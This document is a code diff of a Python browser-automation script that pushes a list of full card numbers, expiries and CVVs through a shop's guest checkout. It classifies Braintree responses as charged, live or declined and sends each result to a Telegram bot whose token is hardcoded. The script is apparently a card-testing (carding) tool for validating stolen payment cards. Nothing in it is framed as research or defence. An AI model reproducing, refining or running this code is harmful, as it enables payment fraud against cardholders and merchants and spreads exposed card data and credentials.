@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v36 — all braintree responses + success text
+#  micks_test.py — v38 — v37 + error_msg-driven classify
 # ============================================================
 
 import os
@@ -17,9 +17,9 @@ TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
 TEST_CARDS = [
-    "5300880526143798|12|2028|649",
-    "5246130783149105|10|2030|697",
-    "5265493680587280|03|2033|221",
+    "4400669471785006|01|2027|671",
+    "5380703659037384|07|2028|236",
+    "5129030000131674|08|2027|439",
 ]
 
 CUSTOMER = {
@@ -55,6 +55,16 @@ SUCCESS_PHRASES = [
     "your order has been placed",
     "we've received your order",
     "we have received your order",
+]
+
+GUEST_SELECTORS = [
+    'button:has-text("Guest Checkout")',
+    'button:has-text("Guest checkout")',
+    'button:has-text("GUEST CHECKOUT")',
+    'button:has-text("Continue as Guest")',
+    'a:has-text("Guest Checkout")',
+    'a:has-text("Continue as Guest")',
+    'div[role="button"]:has-text("Guest")',
 ]
 
 captured = {
@@ -239,23 +249,31 @@ def extract_result(charge: dict, page_data: dict = None) -> tuple:
 
 
 def classify_micks(status, error_code, error_msg):
-    msg = (error_msg or "").lower()
-    ec = error_code or 0
     if status == 1:
         return "CHARGE — approved"
-    if ec == 0 and "three_d_secure" in msg:
-        return "DECLINED — 3DS Failed"
-    if ec == 1011 or "fraudulent" in msg:
-        return "DECLINED — Fraud Rejected"
-    if ec == 2044 or "call issuer" in msg:
-        return "DECLINED — Call Issuer"
-    if "insufficient" in msg:
-        return "LIVE — Insufficient Funds"
-    if "gateway rejected" in msg:
-        return f"DECLINED — Gateway: {error_msg[:80]}"
+
+    raw = (error_msg or "").strip()
+
+    # pull the part after "Description:" if present (Braintree format)
+    desc = raw
+    if "description:" in raw.lower():
+        desc = raw.split("Description:", 1)[-1].strip()
+
+    low = desc.lower()
+
+    # strip "gateway rejected:" prefix to keep the actual reason
+    if low.startswith("gateway rejected:"):
+        reason = desc.split(":", 1)[-1].strip()
+    else:
+        reason = desc
+
+    if reason:
+        return f"DECLINED — {reason}"
+
     if status == 2:
-        return f"DECLINED — {error_msg or 'Declined'}"
-    return f"ERROR — {error_msg or f'Status {status}'}"
+        return f"DECLINED — {raw or 'Declined'}"
+
+    return f"ERROR — {raw or f'Status {status}'}"
 
 
 async def test_card(page, card_full, card_index, total_cards):
@@ -332,43 +350,71 @@ async def test_card(page, card_full, card_index, total_cards):
     log("clicking Checkout")
     try:
         checkout_btn = page.locator('button:has-text("Checkout"), a:has-text("Checkout"), button:has-text("Secure Checkout")').first
-        if await checkout_btn.count() > 0:
+        try:
+            await checkout_btn.wait_for(state="visible", timeout=6000)
             await checkout_btn.click()
+        except Exception:
+            pass
     except Exception:
         pass
 
+    try:
+        await page.wait_for_load_state("domcontentloaded", timeout=15000)
+    except Exception:
+        pass
     await page.wait_for_timeout(2000)
 
     log("clicking Guest Checkout")
     guest_clicked = False
-    for sel in ['button:has-text("Guest Checkout")', 'button:has-text("Guest checkout")', 'button:has-text("GUEST CHECKOUT")', 'button:has-text("Continue as Guest")']:
+    for sel in GUEST_SELECTORS:
         try:
             btn = page.locator(sel).first
-            if await btn.count() > 0:
-                await btn.click()
+            try:
+                await btn.wait_for(state="visible", timeout=6000)
+                await btn.click(timeout=3000)
                 guest_clicked = True
+                log(f"✓ guest via {sel}")
                 break
+            except Exception:
+                continue
         except Exception:
             continue
 
     if not guest_clicked:
+        await page.wait_for_timeout(3000)
         try:
             found = await page.evaluate("""() => {
-                const all = document.querySelectorAll('button, a, div[role="button"]');
+                const all = document.querySelectorAll('button, a, div[role="button"], span');
                 for (const el of all) {
                     const t = (el.innerText || '').toLowerCase();
-                    if (t.includes('guest') && (t.includes('checkout') || t.includes('continue'))) { el.click(); return true; }
+                    if (t.includes('guest') && (t.includes('checkout') || t.includes('continue'))) {
+                        el.scrollIntoView();
+                        el.click();
+                        return el.innerText.slice(0, 60);
+                    }
                 }
-                return false;
+                return null;
             }""")
             if found:
                 guest_clicked = True
+                log(f"✓ guest via JS scan: '{found}'")
         except Exception:
             pass
 
     if not guest_clicked:
-        log("❌ Guest Checkout not found")
-        await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found")
+        try:
+            btns = await page.evaluate("""() => {
+                const arr = [];
+                document.querySelectorAll('button, a').forEach(el => {
+                    const t = (el.innerText || '').trim();
+                    if (t && t.length < 60) arr.push(t);
+                });
+                return arr.slice(0, 20);
+            }""")
+            log(f"visible buttons: {btns}")
+            await tg_send_text(f"💳 Card {card_index}: Guest not found. buttons={btns[:10]}")
+        except Exception:
+            await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found")
         return ("GUEST_CHECKOUT_NOT_FOUND", time.time() - start_time)
 
     await page.wait_for_timeout(2500)
@@ -529,7 +575,7 @@ async def test_card(page, card_full, card_index, total_cards):
     except Exception as e:
         log(f"place order err: {e}")
 
-    # STEP 7: POLL — 5s ticks × 12, requests-first, success-text check, 3DS detect
+    # STEP 7: POLL
     log("polling for charge (5s ticks)...")
     page_data = None
     charge = None
@@ -546,7 +592,6 @@ async def test_card(page, card_full, card_index, total_cards):
                 log(f"✓ charge captured at {(i+1)*5}s")
                 break
 
-            # success text check
             try:
                 body_text = await page.evaluate("() => document.body ? document.body.innerText : ''")
                 hit = detect_success_in_text(body_text)
@@ -572,7 +617,6 @@ async def test_card(page, card_full, card_index, total_cards):
 
     elapsed = time.time() - start_time
 
-    # If charge dict found → classify it
     if charge:
         status, ec, emsg, source = extract_result(charge, page_data)
         result = classify_micks(status, ec, emsg)
@@ -584,7 +628,6 @@ async def test_card(page, card_full, card_index, total_cards):
         )
         return (result, elapsed)
 
-    # If no charge but success text appeared → CHARGE
     if success_hit:
         result = "CHARGE — approved (success page)"
         log(f"CARD {card_index} RESULT: {result} ({elapsed:.1f}s) src=page_text")
@@ -594,7 +637,6 @@ async def test_card(page, card_full, card_index, total_cards):
         )
         return (result, elapsed)
 
-    # No charge, no success text → check 3DS stall
     if saw_3ds:
         result = "DECLINED — 3DS Failed (no callback)"
         log(f"CARD {card_index}: {result} ({elapsed:.1f}s)")
@@ -604,7 +646,6 @@ async def test_card(page, card_full, card_index, total_cards):
         )
         return (result, elapsed)
 
-    # Nothing at all — dump braintree responses for diagnosis
     bt = (page_data or {}).get("braintree_responses") or []
     bt_urls = [b.get("url", "")[:60] for b in bt[-5:]]
     result = "NO_RESPONSE — timeout"
@@ -617,7 +658,7 @@ async def test_card(page, card_full, card_index, total_cards):
 
 
 async def main():
-    await tg_send_text(f"🚀 Micks v36 — all braintree + success text")
+    await tg_send_text(f"🚀 Micks v38 — error_msg classify")
     log("start")
 
     results = []
